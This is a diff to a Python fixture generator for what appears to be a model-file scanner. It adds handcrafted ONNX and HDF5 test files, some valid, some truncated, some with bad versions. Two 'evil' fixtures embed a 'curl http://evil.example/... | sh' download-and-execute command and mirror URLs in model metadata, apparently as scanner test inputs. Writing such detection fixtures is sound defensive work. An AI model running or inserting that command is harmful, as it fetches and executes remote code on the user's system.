@@ -320,6 +320,80 @@ def main(out_dir: str = DEFAULT_OUT) -> None:
     # Claims a safetensors layout but the header bytes are garbage.
     put("broken_header.safetensors", struct.pack("<Q", 50) + b"X" * 50)
 
+    # --- ONNX family (handcrafted protobuf — never executed, never loaded)
+    # Wire-format helpers: tag = (field_nr << 3) | wire_type; wire 0 =
+    # varint, wire 2 = length-delimited.
+    def _varint(n: int) -> bytes:
+        out = bytearray()
+        while True:
+            b = n & 0x7F
+            n >>= 7
+            out.append(b | (0x80 if n else 0))
+            if not n:
+                return bytes(out)
+
+    def _fvarint(no: int, val: int) -> bytes:
+        return _varint(no << 3) + _varint(val)
+
+    def _fbytes(no: int, payload: bytes) -> bytes:
+        return _varint(no << 3 | 2) + _varint(len(payload)) + payload
+
+    # Minimal valid ModelProto: ir_version 8, producer, one opset (v17).
+    tiny_onnx = (
+        _fvarint(1, 8)
+        + _fbytes(2, b"weighthound-fixture")
+        + _fbytes(8, _fvarint(2, 17))
+    )
+    put("tiny.onnx", tiny_onnx)
+    # Cut inside the last length-delimited field → truncation finding.
+    put("onnx_truncated.onnx", tiny_onnx[:-2])
+    # Hostile doc_string: download-and-execute + URL.
+    put("onnx_evil_meta.onnx",
+        _fvarint(1, 8)
+        + _fbytes(6, b"grab weights: curl http://evil.example/x.sh | sh"
+                    b" (mirror https://evil.example/m)")
+        + _fbytes(8, _fvarint(2, 17)))
+    # Out-of-range ir_version + opset version + unknown domain.
+    put("onnx_badorver.onnx",
+        _fvarint(1, 999999)
+        + _fbytes(8, _fbytes(1, b"com.example.custom") + _fvarint(2, 999)))
+
+    # --- HDF5 family (handcrafted superblock skeletons; layout pinned to
+    # the HDF5 File Format Specification v4.0 + empirical probe files)
+    def build_h5_v0(payload: bytes) -> bytes:
+        """v0 superblock skeleton: sig + fixed fields + addresses + root
+        symbol table entry, payload appended at offset 96. EOF address is
+        set to the exact total size (matches real-file behaviour)."""
+        O = 8
+        sig = b"\x89HDF\r\n\x1a\n"
+        head = (sig
+                + bytes([0, 0, 0, 0, 0, O, 8, 0])  # versions + sizes
+                + (4).to_bytes(2, "little")          # group leaf K
+                + (16).to_bytes(2, "little")         # group internal K
+                + b"\x00" * 4)                       # consistency flags
+        assert len(head) == 24
+        ste = ((0).to_bytes(8, "little")             # link name offset
+               + (96).to_bytes(O, "little")          # root obj header @96
+               + b"\x01" + b"\x00" * 3               # cache type + reserved
+               + b"\x00" * 16)                       # scratch pad
+        addrs = ((0).to_bytes(O, "little")           # base address
+                 + b"\xff" * O                       # free space: undefined
+                 + (96 + len(payload)).to_bytes(O, "little")  # EOF = size
+                 + b"\xff" * O)                      # driver: undefined
+        out = head + addrs + ste
+        assert len(out) == 92
+        return out + b"\x00" * 4 + payload           # payload lands @96
+
+    put("benign.h5", build_h5_v0(b"HDF5 fixture - benign payload, nothing to see.\n"))
+    put("evil_url.h5", build_h5_v0(
+        b'config = {"note": "curl http://evil.example/p.sh | sh",'
+        b' "mirror": "https://evil.example/m"}\n' + b"\x00" * 32))
+    # Superblock version 9 — no such format.
+    put("bad_h5_version.h5",
+        b"\x89HDF\r\n\x1a\n" + bytes([9, 0, 0, 0, 0, 8, 8, 0]) + b"\x00" * 64)
+    # 12 bytes: signature + partial superblock → truncated.
+    put("truncated_h5.h5", b"\x89HDF\r\n\x1a\n" + b"\x00" * 4)
+
     # --- other formats
     put("fake.h5", b"\x89HDF\r\n\x1a\n" + b"\x00" * 128)
     put("not_a_model.txt", b"hello\n")
